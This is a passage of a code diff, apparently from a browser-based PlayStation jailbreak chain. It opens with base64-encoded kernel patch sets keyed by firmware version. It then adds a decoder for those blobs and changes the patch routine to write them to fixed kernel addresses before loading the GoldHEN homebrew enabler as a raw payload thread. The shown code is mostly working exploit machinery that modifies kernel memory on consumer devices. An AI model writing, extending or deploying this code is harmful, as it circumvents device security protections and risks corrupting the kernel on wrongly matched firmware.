HCBAAA62ZEiZG5BAAAZkSJmbUEAADGgRYdOQDrZomBZHIbAMeBGHgbAJDpPAHHgRDhOwBIMcDDxoE6qB8AN8aBPagfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYExVhIAuOsGAAC/BQAAAGaJgXNWEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImBe1YSALgEAAAAZomBjVYSALhJi///x4GJVhIASYuH0MaBj1YSAADHgZZWEgBJi7ewZomRmlYSAMaBnFYSAADHga5WEgBJi4dAZomxslYSAMaBtFYSAADHgbtWEgBJi7cgZom5v1YSAMaBwVYSAADHgdNWEgBJjb/AZkSJgddWEgDGgdlWEgAAx4HfVhIASY2/4GZEiYnjVhIAxoHlVhIAAMeB8lYSAEmNvwBmRImR9lYSAMaB+FYSAADHgf5WEgBJjb8gZkSJmQJXEgDGgQRXEgAAZomBD1cSAMaBEVcSAP8PIMBIDQAAAQAPIsAxwMM=","14.00":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFDehsAuOsEAABBuesAAABBuusAAABmiYFcyy8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomxU3obAGaJuXN6GwBmRImBhIZiAMaBzQoAAOvGgZ3XKwDrxoHh1ysA68aBXdgrAOvGgaHYKwDrxoFN2isA68aB/d4rAOvGgc3fKwDrZkSJiW+PYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcYfOQDrZomBBHUbAMeBuHobAJDpPAHHgcDjOwBIMcDDxoHaqh8AN8aB3aofADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVxIAuOsGAAC/BQAAAGaJgdNXEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21cSALgEAAAAZomB7VcSALhJi///x4HpVxIASYuH0MaB71cSAADHgfZXEgBJi7ewZomR+lcSAMaB/FcSAADHgQ5YEgBJi4dAZomxElgSAMaBFFgSAADHgRtYEgBJi7cgZom5H1gSAMaBIVgSAADHgTNYEgBJjb/AZkSJgTdYEgDGgTlYEgAAx4E/WBIASY2/4GZEiYlDWBIAxoFFWBIAAMeBUlgSAEmNvwBmRImRVlgSAMaBWFgSAADHgV5YEgBJjb8gZkSJmWJYEgDGgWRYEgAAZomBb1gSAMaBcVgSAP8PIMBIDQAAAQAPIsAxwMM=","14.02":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYFjfBsAuOsEAABBuesAAABBuusAAABmiYG8zi8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomxc3wbAGaJuZN8GwBmRImBBItiAMaBzQoAAOvGgZ3aKwDrxoHh2isA68aBXdsrAOvGgaHbKwDrxoFN3SsA68aB/eErAOvGgc3iKwDrZkSJie+TYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgTYjOQDrZomBJHcbAMeB2HwbAJDpPAHHgZDnOwBIMcDDxoHarh8AN8aB3a4fADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGhVxIAuOsGAAC/BQAAAGaJgeNXEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB61cSALgEAAAAZomB/VcSALhJi///x4H5VxIASYuH0MaB/1cSAADHgQZYEgBJi7ewZomRClgSAMaBDFgSAADHgR5YEgBJi4dAZomxIlgSAMaBJFgSAADHgStYEgBJi7cgZom5L1gSAMaBMVgSAADHgUNYEgBJjb/AZkSJgUdYEgDGgUlYEgAAx4FPWBIASY2/4GZEiYlTWBIAxoFVWBIAAMeBYlgSAEmNvwBmRImRZlgSAMaBaFgSAADHgW5YEgBJjb8gZkSJmXJYEgDGgXRYEgAAZomBf1gSAMaBgVgSAP8PIMBIDQAAAQAPIsAxwMM="};
+function decodeEmbeddedPatchset(encoded) {
+  if (!encoded) return new Uint8Array(0);
+  const alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+  const out = new Uint8Array(Math.floor(encoded.length * 3 / 4) + 3);
+  let acc = 0, bits = 0, pos = 0;
+  for (let i = 0; i < encoded.length; i++) {
+    const ch = encoded.charAt(i);
+    if (ch === "=") break;
+    const value = alphabet.indexOf(ch);
+    if (value < 0) throw new Error("Invalid embedded patchset encoding");
+    acc = ((acc << 6) | value) >>> 0;
+    bits += 6;
+    if (bits >= 8) { bits -= 8; out[pos++] = (acc >>> bits) & 255; }
+  }
+  return out.slice(0, pos);
+}
+
 async function runPatchSet(room) {
   const c = host();
-  let pset = null;
-  try {
-    /* One set per firmware. The blob writes fixed kernel addresses -- 57 of
-       them on 14.00 -- so the wrong one does not merely fail, it writes into
-       a kernel that has those addresses somewhere else. */
-    const r2 = await fetch("patchset-" + FW_KEY.replace(".", "") + ".bin");
-    if (r2.ok) pset = new Uint8Array(await r2.arrayBuffer());
-  } catch (e) {}
+  /* A build that knows this firmware installs its own patches, and it decides
+     that by asking a syscall handler whether GoldHEN is already in place. Our
+     set writes exactly what that handler looks for, so such a build sees
+     itself as installed and returns without starting anything. ?patchset=0
+     leaves the kernel untouched and lets it do its own install. */
+  const wunsch = STATE.ctx && STATE.ctx.params && STATE.ctx.params.get("patchset");
+  if (wunsch === "0") {
+    say("[g] [0] patch set skipped on request -- the payload installs its own");
+    return true;
+  }
+  const pset = decodeEmbeddedPatchset(EMBEDDED_PATCHSETS[FW_KEY] || "");
   if (!pset || !pset.length) {
     say("[g] no patch set for firmware " + FW_KEY
         + " -- GoldHEN will not be started without it");
@@ -891,9 +1230,8 @@ async function runPatchSet(room) {
        padding RW.
      - raw payload: begins with `e9` (jmp rel32), like hen.bin. Mapped and
        started as a thread.
-   A GoldHEN build of 297,496 bytes is the second form; going by its name it
-   would have taken the composite path and been rejected by the length
-   check. */
+   A GoldHEN loader is the second form; going by its name it would have taken
+   the composite path and been rejected by the length check. */
 async function loadEnabler(url, k, kbase, room) {
   const blob = await fetchBytes(url, "e");
   if (blob === null) return false;
